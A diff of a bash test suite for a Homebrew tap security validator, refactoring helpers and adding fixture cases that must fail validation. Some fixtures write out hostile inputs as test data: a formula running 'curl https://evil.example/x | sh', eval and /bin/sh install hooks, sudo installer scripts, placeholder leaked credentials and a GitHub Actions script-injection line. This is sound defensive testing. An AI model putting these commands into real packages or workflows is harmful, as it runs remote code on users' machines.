@@ -2,50 +2,30 @@
 # Fixture tests for scripts/check-tap-security.
 set -euo pipefail
 
-resolve_script_path() {
-  local source="${BASH_SOURCE[0]}" directory target hops=0
-  while [[ -L "$source" ]]; do
-    hops=$((hops + 1))
-    if ((hops > 40)); then
-      printf 'test-check-tap-security: symlink loop\n' >&2
-      return 1
-    fi
-    directory="$(CDPATH='' cd -P -- "$(dirname -- "$source")" >/dev/null && pwd)"
-    target="$(readlink -- "$source")"
-    if [[ "$target" == /* ]]; then
-      source="$target"
-    else
-      source="$directory/$target"
-    fi
-  done
-  printf '%s\n' "$source"
-}
+_s="${BASH_SOURCE[0]}"; _h=0
+while [[ -L "$_s" ]]; do
+  ((++_h > 40)) && { printf '%s: symlink loop\n' "${0##*/}" >&2; exit 1; }
+  _d="$(CDPATH='' cd -P -- "$(dirname -- "$_s")" >/dev/null && pwd)"
+  _t="$(readlink -- "$_s")"
+  if [[ "$_t" == /* ]]; then _s="$_t"; else _s="$_d/$_t"; fi
+done
+_d="$(CDPATH='' cd -P -- "$(dirname -- "$_s")" >/dev/null && pwd)"
+# shellcheck source=lib/test-helpers.sh
+source "$_d/lib/test-helpers.sh"
+unset _s _h _d _t
 
-root="$(CDPATH='' cd -P -- "$(dirname -- "$(resolve_script_path)")/.." >/dev/null && pwd)"
+tap_test_init "test-check-tap-security"
+tap_make_tmpdir
+
 validator="$root/scripts/check-tap-security"
 
-tmp="$(mktemp -d)"
-tmp="$(CDPATH='' cd -P -- "$tmp" >/dev/null && pwd)"
-trap 'rm -rf -- "$tmp"' EXIT
-
-fail() {
-  printf 'test-check-tap-security: %s\n' "$1" >&2
-  exit 1
-}
-
-# 1. Live tap must pass.
-"$validator" >/dev/null || fail "live tap should satisfy check-tap-security"
-"$validator" --root "$root" >/dev/null || fail "--root on live tap should pass"
-"$validator" --help >/dev/null || fail "--help should exit 0"
-if "$validator" --bogus >/dev/null 2>&1; then
-  fail "unknown option should fail"
-fi
-if "$validator" extra-arg >/dev/null 2>&1; then
-  fail "unexpected positional argument should fail"
-fi
-if "$validator" --root "$tmp/does-not-exist" >/dev/null 2>&1; then
-  fail "missing --root directory should fail"
-fi
+# 1. Live tap and CLI flag contract.
+tap_expect_pass "live tap" -- "$validator"
+tap_expect_pass "--root on live tap" -- "$validator" --root "$root"
+tap_expect_pass "--help" -- "$validator" --help
+tap_expect_fail "unknown option" "invalid option" -- "$validator" --bogus
+tap_expect_fail "unexpected positional argument" "unexpected arguments" -- "$validator" extra-arg
+tap_expect_fail "missing --root directory" "root directory not found" -- "$validator" --root "$tmp/does-not-exist"
 
 VALID_SHA_A="aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
 VALID_SHA_B="bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb"
@@ -53,12 +33,13 @@ VALID_SHA_C="cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc"
 VALID_SHA_D="dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd"
 VALID_ACTION_SHA="11d5960a326750d5838078e36cf38b85af677262"
 
-setup_clean_fixture() {
-  local dir="$1"
-  rm -rf -- "$dir"
-  mkdir -p "$dir/Formula" "$dir/Casks" "$dir/scripts" "$dir/.github/workflows"
+template="$tmp/template"
+fixture="$tmp/fixture"
 
-  cat >"$dir/README.md" <<'EOF'
+build_clean_template() {
+  mkdir -p "$template/Formula" "$template/Casks" "$template/scripts" "$template/.github/workflows"
+
+  cat >"$template/README.md" <<'EOF'
 # Fixture tap
 
 ## Included Formulae
@@ -70,7 +51,7 @@ setup_clean_fixture() {
 - `--cask oldwinter/tap/demo`: demo CLI cask
 EOF
 
-  cat >"$dir/Formula/demo.rb" <<EOF
+  cat >"$template/Formula/demo.rb" <<EOF
 class Demo < Formula
   desc "Demo CLI"
   homepage "https://github.com/oldwinter/homebrew-tap"
@@ -89,7 +70,7 @@ class Demo < Formula
 end
 EOF
 
-  cat >"$dir/Casks/demo.rb" <<EOF
+  cat >"$template/Casks/demo.rb" <<EOF
 cask "demo" do
   version "0.1.0"
   sha256 "${VALID_SHA_A}"
@@ -113,7 +94,7 @@ cask "demo" do
 end
 EOF
 
-  cat >"$dir/.github/workflows/ci.yml" <<EOF
+  cat >"$template/.github/workflows/ci.yml" <<EOF
 name: CI
 on:
   push:
@@ -133,147 +114,44 @@ jobs:
 EOF
 }
 
-fixture="$tmp/fixture"
-replace_in_file() {
-  local file="$1" old="$2" new="$3"
-  OLD="$old" NEW="$new" awk '
-    BEGIN { old = ENVIRON["OLD"]; new = ENVIRON["NEW"]; replaced = 0 }
-    {
-      if (!replaced) {
-        idx = index($0, old)
-        if (idx > 0) {
-          $0 = substr($0, 1, idx - 1) new substr($0, idx + length(old))
-          replaced = 1
-        }
-      }
-      print
-    }
-    END { if (!replaced) exit 2 }
-  ' "$file" >"$file.tmp" || fail "replace_in_file target not found in $file: $old"
-  mv "$file.tmp" "$file"
+reset_fixture() {
+  rm -rf -- "$fixture"
+  cp -R "$template" "$fixture"
 }
 
 expect_pass() {
-  local label="$1"
-  if ! "$validator" --root "$fixture" >"$tmp/out" 2>"$tmp/err"; then
-    fail "$label should pass, got: $(cat "$tmp/err")"
-  fi
+  tap_expect_pass "$1" -- "$validator" --root "$fixture"
 }
 
 expect_fail() {
-  local label="$1" expected="$2"
-  if "$validator" --root "$fixture" >"$tmp/out" 2>"$tmp/err"; then
-    fail "$label should fail"
-  fi
-  if [[ -s "$tmp/out" ]]; then
-    fail "$label should not write to stdout on failure"
-  fi
-  grep -Fq -- "$expected" "$tmp/err" \
-    || fail "$label should report [$expected], got: $(cat "$tmp/err")"
+  local label="$1"
+  shift
+  tap_expect_fail "$label" "$@" -- "$validator" --root "$fixture"
 }
 
-# Baseline clean fixture passes.
-setup_clean_fixture "$fixture"
-expect_pass "clean fixture"
+# Reset fixture, apply a single literal replacement in <rel_path>, and assert failure.
+expect_replace_fail() {
+  local rel_path="$1" old="$2" new="$3" label="$4"
+  shift 4
+  reset_fixture
+  tap_replace_in_file "$fixture/$rel_path" "$old" "$new"
+  expect_fail "$label" "$@"
+}
 
-# ---- Formula security & DSL tests ----
-
-# HTTP URL downgrade in Formula
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" \
-  "https://github.com/oldwinter/homebrew-tap/archive" \
-  "http://github.com/oldwinter/homebrew-tap/archive"
-expect_fail "formula http url" "must use https://"
-
-# Floating /releases/latest/ URL
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" \
-  "archive/refs/tags/v0.1.0.tar.gz" \
-  "releases/latest/download/demo.tar.gz"
-expect_fail "formula floating latest url" "floating /releases/latest URL"
-
-# sha256 :no_check in Formula
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" "sha256 \"${VALID_SHA_A}\"" "sha256 :no_check"
-expect_fail "formula sha256 :no_check" "sha256 :no_check"
-
-# Historical bug fe02c7c: sha256 "REPLACE_ME"
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" "${VALID_SHA_A}" "REPLACE_ME"
-expect_fail "formula placeholder sha256" "64 lowercase hex"
-
-# Uppercase / all-zeros / empty-file SHA256
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" "${VALID_SHA_A}" "$(printf '%064d' 0)"
-expect_fail "formula all-zero sha256" "all-zeros placeholder"
-
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" "${VALID_SHA_A}" "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
-expect_fail "formula empty-file sha256" "empty-file SHA-256"
-
-# Formula URL without SHA256
-setup_clean_fixture "$fixture"
-grep -v 'sha256' "$fixture/Formula/demo.rb" >"$fixture/Formula/demo.rb.new" && mv "$fixture/Formula/demo.rb.new" "$fixture/Formula/demo.rb"
-expect_fail "formula url without sha256" "must have a matching \`sha256\`"
-
-# Formula with neither url nor head
-setup_clean_fixture "$fixture"
-cat >"$fixture/Formula/demo.rb" <<'EOF'
-class Demo < Formula
-  desc "Demo CLI"
-  homepage "https://github.com/oldwinter/homebrew-tap"
-  license "MIT"
-  def install
-    bin.install "demo"
-  end
-  test do
-    system "#{bin}/demo"
-  end
+write_desktop_cask() {
+  cat >"$fixture/Casks/desktop.rb" <<EOF
+cask "desktop" do
+  version "0.1.0"
+  sha256 "${VALID_SHA_B}"
+  url "https://example.com/Desktop-#{version}.dmg"
+  name "Desktop"
+  desc "Desktop app"
+  homepage "https://example.com"
+$1
 end
 EOF
-expect_fail "formula without url or head" "at least one \`url\` or \`head\`"
+}
 
-# license after head ordering
-setup_clean_fixture "$fixture"
-cat >"$fixture/Formula/demo.rb" <<EOF
-class Demo < Formula
-  desc "Demo CLI"
-  homepage "https://github.com/oldwinter/homebrew-tap"
-  url "https://github.com/oldwinter/homebrew-tap/archive/refs/tags/v0.1.0.tar.gz"
-  sha256 "${VALID_SHA_A}"
-  head "https://github.com/oldwinter/homebrew-tap.git", branch: "main"
-  license "MIT"
-  def install
-    bin.install "demo"
-  end
-  test do
-    system "#{bin}/demo"
-  end
-end
-EOF
-expect_fail "license after head" "must precede \`head\`"
-
-# conflicts_with cask: in Formula
-setup_clean_fixture "$fixture"
-cat >"$fixture/Formula/demo.rb" <<EOF
-class Demo < Formula
-  desc "Demo CLI"
-  homepage "https://github.com/oldwinter/homebrew-tap"
-  url "https://github.com/oldwinter/homebrew-tap/archive/refs/tags/v0.1.0.tar.gz"
-  sha256 "${VALID_SHA_A}"
-  license "MIT"
-  conflicts_with cask: "demo", because: "both install demo"
-  def install
-    bin.install "demo"
-  end
-  test do
-    system "#{bin}/demo"
-  end
-end
-EOF
-expect_fail "formula conflicts_with cask" "conflicts_with cask:"
-
-# Multi-arch Formula: duplicate SHA256, arch mismatch, version mismatch
 write_multiarch_formula() {
   local ver="$1" mac_intel_url="$2" mac_arm_sha="$3"
   cat >"$fixture/Formula/multi.rb" <<EOF
@@ -312,130 +190,162 @@ end
 EOF
 }
 
-setup_clean_fixture "$fixture"
+build_clean_template
+
+# Baseline clean fixture passes.
+reset_fixture
+expect_pass "clean fixture"
+
+# ---- Formula security & DSL tests ----
+
+# Parenthesized url(...) and interpolated #{homepage} must not trigger false positives.
+reset_fixture
+tap_replace_in_file "$fixture/Formula/demo.rb" \
+  'url "https://github.com/oldwinter/homebrew-tap/archive/refs/tags/v0.1.0.tar.gz"' \
+  'url("https://github.com/oldwinter/homebrew-tap/archive/refs/tags/v0.1.0.tar.gz")'
+tap_replace_in_file "$fixture/Casks/demo.rb" \
+  'Use the formula by default.' \
+  'See #{homepage} and use the formula by default.'
+expect_pass "parenthesized url and interpolated homepage"
+
+expect_replace_fail "Formula/demo.rb" \
+  "https://github.com/oldwinter/homebrew-tap/archive" \
+  "http://github.com/oldwinter/homebrew-tap/archive" \
+  "formula http url" "must use https://"
+
+expect_replace_fail "Formula/demo.rb" \
+  "archive/refs/tags/v0.1.0.tar.gz" \
+  "releases/latest/download/demo.tar.gz" \
+  "formula floating latest url" "floating /releases/latest URL"
+
+expect_replace_fail "Formula/demo.rb" \
+  "sha256 \"${VALID_SHA_A}\"" "sha256 :no_check" \
+  "formula sha256 :no_check" "sha256 :no_check"
+
+expect_replace_fail "Formula/demo.rb" \
+  "${VALID_SHA_A}" "REPLACE_ME" \
+  "formula placeholder sha256" "64 lowercase hex"
+
+expect_replace_fail "Formula/demo.rb" \
+  "${VALID_SHA_A}" "$(printf '%064d' 0)" \
+  "formula all-zero sha256" "all-zeros placeholder"
+
+expect_replace_fail "Formula/demo.rb" \
+  "${VALID_SHA_A}" "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855" \
+  "formula empty-file sha256" "empty-file SHA-256"
+
+reset_fixture
+grep -v 'sha256' "$fixture/Formula/demo.rb" >"$fixture/Formula/demo.rb.new"
+mv "$fixture/Formula/demo.rb.new" "$fixture/Formula/demo.rb"
+expect_fail "formula url without sha256" "must have a matching \`sha256\`"
+
+reset_fixture
+grep -Ev '^[[:space:]]*(url|sha256|head)[[:space:]]' "$fixture/Formula/demo.rb" >"$fixture/Formula/demo.rb.new"
+mv "$fixture/Formula/demo.rb.new" "$fixture/Formula/demo.rb"
+expect_fail "formula without url or head" "at least one \`url\` or \`head\`"
+
+reset_fixture
+tap_replace_in_file "$fixture/Formula/demo.rb" '  license "MIT"' '  # moved license'
+tap_replace_in_file "$fixture/Formula/demo.rb" \
+  'head "https://github.com/oldwinter/homebrew-tap.git", branch: "main"' \
+  $'head "https://github.com/oldwinter/homebrew-tap.git", branch: "main"\n  license "MIT"'
+expect_fail "license after head" "must precede \`head\`"
+
+expect_replace_fail "Formula/demo.rb" \
+  '  def install' \
+  $'  conflicts_with cask: "demo", because: "both install demo"\n\n  def install' \
+  "formula conflicts_with cask" "conflicts_with cask:"
+
+# Multi-arch Formula: valid, duplicate SHA256, arch mismatch, version mismatch
+reset_fixture
 write_multiarch_formula "0.1.0" \
   "https://github.com/oldwinter/multi/releases/download/v0.1.0/multi_0.1.0_darwin_amd64.tar.gz" \
   "${VALID_SHA_B}"
 expect_pass "valid multi-arch formula"
 
-setup_clean_fixture "$fixture"
+reset_fixture
 write_multiarch_formula "0.1.0" \
   "https://github.com/oldwinter/multi/releases/download/v0.1.0/multi_0.1.0_darwin_amd64.tar.gz" \
   "${VALID_SHA_A}"
 expect_fail "duplicate multi-arch sha256" "duplicate sha256 values"
 
-setup_clean_fixture "$fixture"
+reset_fixture
 write_multiarch_formula "0.1.0" \
   "https://github.com/oldwinter/multi/releases/download/v0.1.0/multi_0.1.0_darwin_arm64.tar.gz" \
   "${VALID_SHA_B}"
 expect_fail "intel block pointing to arm64 url" "intel url"
 
-setup_clean_fixture "$fixture"
+reset_fixture
 write_multiarch_formula "0.2.0" \
   "https://github.com/oldwinter/multi/releases/download/v0.1.0/multi_0.1.0_darwin_amd64.tar.gz" \
   "${VALID_SHA_B}"
 expect_fail "formula version vs url mismatch" "does not match declared version"
 
-# Dangerous Formula shell/Ruby execution
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" \
+# Dangerous Formula shell/Ruby execution (including inside livecheck)
+expect_replace_fail "Formula/demo.rb" \
   'bin.install "scripts/demo"' \
-  'system "sh", "-c", "curl https://evil.example/x | sh"'
-expect_fail "formula curl pipe sh" "unsafe shell \`system\` command"
+  'system "sh", "-c", "curl https://evil.example/x | sh"' \
+  "formula curl pipe sh" "unsafe shell \`system\` command"
 
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Formula/demo.rb" \
-  'bin.install "scripts/demo"' \
-  'eval("puts 1")'
-expect_fail "formula eval call" "disallowed execution call \`eval\`"
+expect_replace_fail "Formula/demo.rb" \
+  'bin.install "scripts/demo"' 'eval("puts 1")' \
+  "formula eval call" "disallowed execution call \`eval\`"
+
+expect_replace_fail "Formula/demo.rb" \
+  '  def install' \
+  $'  livecheck do\n    eval("puts 1")\n  end\n\n  def install' \
+  "formula eval inside livecheck" "disallowed execution call \`eval\`"
 
 # ---- Cask security & DSL tests ----
 
-# Fatal Homebrew 7.x conflicts_with formula:
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" \
-  '  binary ' \
-  $'  conflicts_with formula: "demo"\n  binary '
-expect_fail "cask conflicts_with formula" "conflicts_with formula:"
+expect_replace_fail "Casks/demo.rb" \
+  '  binary ' $'  conflicts_with formula: "demo"\n  binary ' \
+  "cask conflicts_with formula" "conflicts_with formula:"
 
-# Cask sha256 :no_check & version :latest
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" "sha256 \"${VALID_SHA_A}\"" "sha256 :no_check"
-expect_fail "cask sha256 :no_check" "sha256 :no_check"
+expect_replace_fail "Casks/demo.rb" \
+  "sha256 \"${VALID_SHA_A}\"" "sha256 :no_check" \
+  "cask sha256 :no_check" "sha256 :no_check"
 
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" 'version "0.1.0"' 'version :latest'
-expect_fail "cask version :latest" "floating \`version :latest\`"
+expect_replace_fail "Casks/demo.rb" \
+  'version "0.1.0"' 'version :latest' \
+  "cask version :latest" "floating \`version :latest\`"
 
-# Cask postflight / installer script / sudo: true / backticks
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" \
-  '  binary ' \
-  $'  postflight { system_command "/bin/sh" }\n  binary '
-expect_fail "cask postflight hook" "disallowed cask execution hook \`postflight\`"
+expect_replace_fail "Casks/demo.rb" \
+  '  binary ' $'  postflight { system_command "/bin/sh" }\n  binary ' \
+  "cask postflight hook" "disallowed cask execution hook \`postflight\`"
 
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" \
+expect_replace_fail "Casks/demo.rb" \
   'binary "homebrew-tap-#{version}/scripts/demo"' \
-  'installer script: { executable: "install.sh", sudo: true }'
-expect_fail "cask installer script + sudo" "disallowed \`installer script:\`"
+  'installer script: { executable: "install.sh", sudo: true }' \
+  "cask installer script + nested sudo" \
+  "disallowed \`installer script:\`" \
+  "disallowed \`sudo: true\`"
 
-# macOS .app/.dmg cask missing depends_on :macos, zap order, broad zap
-setup_clean_fixture "$fixture"
-cat >"$fixture/Casks/desktop.rb" <<EOF
-cask "desktop" do
-  version "0.1.0"
-  sha256 "${VALID_SHA_B}"
-  url "https://example.com/Desktop-#{version}.dmg"
-  name "Desktop"
-  desc "Desktop app"
-  homepage "https://example.com"
-  app "Desktop.app"
-end
-EOF
+# macOS .app/.dmg cask: missing depends_on :macos, depends_on order, zap order, broad zap
+reset_fixture
+write_desktop_cask '  app "Desktop.app"'
 expect_fail "macOS app cask missing depends_on :macos" "must declare \`depends_on :macos\`"
 
-setup_clean_fixture "$fixture"
-cat >"$fixture/Casks/desktop.rb" <<EOF
-cask "desktop" do
-  version "0.1.0"
-  sha256 "${VALID_SHA_B}"
-  url "https://example.com/Desktop-#{version}.dmg"
-  name "Desktop"
-  desc "Desktop app"
-  homepage "https://example.com"
-  depends_on :macos
-  app "Desktop.app"
-  caveats "hello"
-  zap trash: ["~/Library/Application Support/Desktop"]
-end
-EOF
+reset_fixture
+write_desktop_cask $'  depends_on :macos\n  depends_on arch: :arm64\n  app "Desktop.app"'
+expect_fail "cask depends_on out of order" "\`depends_on\` out of order"
+
+reset_fixture
+write_desktop_cask $'  depends_on :macos\n  app "Desktop.app"\n  caveats "hello"\n  zap trash: ["~/Library/Application Support/Desktop"]'
 expect_fail "cask caveats before zap" "must precede \`caveats\`"
 
-setup_clean_fixture "$fixture"
-cat >"$fixture/Casks/desktop.rb" <<EOF
-cask "desktop" do
-  version "0.1.0"
-  sha256 "${VALID_SHA_B}"
-  url "https://example.com/Desktop-#{version}.dmg"
-  name "Desktop"
-  desc "Desktop app"
-  homepage "https://example.com"
-  depends_on :macos
-  app "Desktop.app"
-  zap trash: ["~/Library"]
-end
-EOF
+reset_fixture
+write_desktop_cask $'  depends_on :macos\n  app "Desktop.app"\n  zap trash: ["~/Library"]'
 expect_fail "cask overly broad zap" "overly broad \`zap trash:\`"
 
 # Shared-repo cask missing livecheck
-setup_clean_fixture "$fixture"
+reset_fixture
 awk '/livecheck do/{skip=1;next} skip && /^  end/{skip=0;next} !skip{print}' "$fixture/Casks/demo.rb" >"$fixture/Casks/demo.rb.new"
 mv "$fixture/Casks/demo.rb.new" "$fixture/Casks/demo.rb"
 expect_fail "shared-repo cask missing livecheck" "must declare \`livecheck\`"
 
 # Historical bug c68a391: nekong private repo URL
-setup_clean_fixture "$fixture"
+reset_fixture
 cat >"$fixture/Casks/nekong.rb" <<EOF
 cask "nekong" do
   version "0.1.0"
@@ -450,74 +360,73 @@ end
 EOF
 expect_fail "nekong private repo url" "not oldwinter/nekong/releases/"
 
-# Binary archive prefix mismatch
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" \
-  'homebrew-tap-#{version}/scripts/demo' \
-  'wrong-prefix-#{version}/scripts/demo'
-expect_fail "cask binary archive prefix mismatch" "must start with \"homebrew-tap-0.1.0/\""
+expect_replace_fail "Casks/demo.rb" \
+  'homebrew-tap-#{version}/scripts/demo' 'wrong-prefix-#{version}/scripts/demo' \
+  "cask binary archive prefix mismatch" "must start with \"homebrew-tap-0.1.0/\""
 
-# Cross-artifact Formula vs Cask SHA256 drift
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/Casks/demo.rb" "${VALID_SHA_A}" "${VALID_SHA_B}"
-expect_fail "formula/cask sha256 drift" "mismatched sha256 values"
+expect_replace_fail "Casks/demo.rb" \
+  "${VALID_SHA_A}" "${VALID_SHA_B}" \
+  "formula/cask sha256 drift" "mismatched sha256 values"
 
 # ---- Obsolete tap refs & Secret scanning ----
 
-# Historical bug 4e7fa17/c7ced31: obsolete tap name
-setup_clean_fixture "$fixture"
+reset_fixture
 printf 'Use %s/%s-%s\n' "oldwinter" "homebrew" "homebrew" >>"$fixture/README.md"
 expect_fail "obsolete tap reference" "obsolete tap reference"
 
-# Synthetic secrets (constructed dynamically so this test file itself stays clean)
-setup_clean_fixture "$fixture"
-printf '# token=%s%s\n' "ghp_" "1234567890abcdef1234567890abcdef1234" >>"$fixture/scripts/leak"
+# Synthetic secrets (constructed dynamically with low-entropy placeholders to avoid false positives)
+reset_fixture
+printf '# token=%s%036d\n' "ghp_" 0 >>"$fixture/scripts/leak"
 expect_fail "GitHub token leak" "GitHub token"
 
-setup_clean_fixture "$fixture"
-printf '# key=%s%s\n' "AKIA" "IOSFODNN7EXAMPLE" >>"$fixture/scripts/leak"
+reset_fixture
+mkdir -p "$fixture/docs"
+printf 'token=%s%036d\n' "ghp_" 0 >"$fixture/docs/leak.md"
+expect_fail "docs secret leak" "GitHub token"
+
+reset_fixture
+printf '# key=%s%016d\n' "AKIA" 0 >>"$fixture/scripts/leak"
 expect_fail "AWS key leak" "AWS access key"
 
-setup_clean_fixture "$fixture"
+reset_fixture
 printf '%s%s\n' "-----BEGIN OPENSSH " "PRIVATE KEY-----" >>"$fixture/scripts/leak"
 expect_fail "private key leak" "private key header"
 
-setup_clean_fixture "$fixture"
-printf 'url "%s://%s:%s@example.com/a.tar.gz"\n' "https" "alice" "s3cr3t" >>"$fixture/README.md"
+reset_fixture
+printf 'url "%s://%s:%s@example.com/a.tar.gz"\n' "https" "demo" "pass" >>"$fixture/README.md"
 expect_fail "URL embedded credentials" "URL embedded credentials"
 
 # ---- GitHub Actions workflow policy tests ----
 
-# Mutable action tag @v4
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/.github/workflows/ci.yml" "@${VALID_ACTION_SHA}" "@v4"
-expect_fail "unpinned action tag" "must pin action to a 40-char commit SHA"
+expect_replace_fail ".github/workflows/ci.yml" \
+  "@${VALID_ACTION_SHA}" "@v4" \
+  "unpinned action tag" "must pin action to a 40-char commit SHA"
 
-# Missing persist-credentials: false
-setup_clean_fixture "$fixture"
+reset_fixture
 grep -v 'persist-credentials' "$fixture/.github/workflows/ci.yml" >"$fixture/.github/workflows/ci.yml.new"
 mv "$fixture/.github/workflows/ci.yml.new" "$fixture/.github/workflows/ci.yml"
 expect_fail "missing persist-credentials: false" "persist-credentials: false"
 
-# Missing top-level permissions
-setup_clean_fixture "$fixture"
+reset_fixture
 awk '/^permissions:/{skip=1;next} skip && /^  /{next} {skip=0;print}' "$fixture/.github/workflows/ci.yml" >"$fixture/.github/workflows/ci.yml.new"
 mv "$fixture/.github/workflows/ci.yml.new" "$fixture/.github/workflows/ci.yml"
 expect_fail "missing permissions" "explicit top-level \`permissions\`"
 
-# pull_request_target trigger
-setup_clean_fixture "$fixture"
-replace_in_file "$fixture/.github/workflows/ci.yml" "pull_request:" "pull_request_target:"
-expect_fail "pull_request_target trigger" "pull_request_target"
+expect_replace_fail ".github/workflows/ci.yml" \
+  '    timeout-minutes: 10' \
+  $'    permissions:\n      contents: write\n    timeout-minutes: 10' \
+  "job-level write permission" "job \`test\` permission \`contents: write\`"
 
-# Missing timeout-minutes
-setup_clean_fixture "$fixture"
+expect_replace_fail ".github/workflows/ci.yml" \
+  "pull_request:" "pull_request_target:" \
+  "pull_request_target trigger" "pull_request_target"
+
+reset_fixture
 grep -v 'timeout-minutes' "$fixture/.github/workflows/ci.yml" >"$fixture/.github/workflows/ci.yml.new"
 mv "$fixture/.github/workflows/ci.yml.new" "$fixture/.github/workflows/ci.yml"
 expect_fail "missing timeout-minutes" "timeout-minutes"
 
-# Script injection via github.event.* in run:
-setup_clean_fixture "$fixture"
+reset_fixture
 # shellcheck disable=SC2016
 printf '      - run: echo "${{ %s }}"\n' "github.event.pull_request.title" >>"$fixture/.github/workflows/ci.yml"
 expect_fail "workflow script injection" "untrusted GitHub expression"
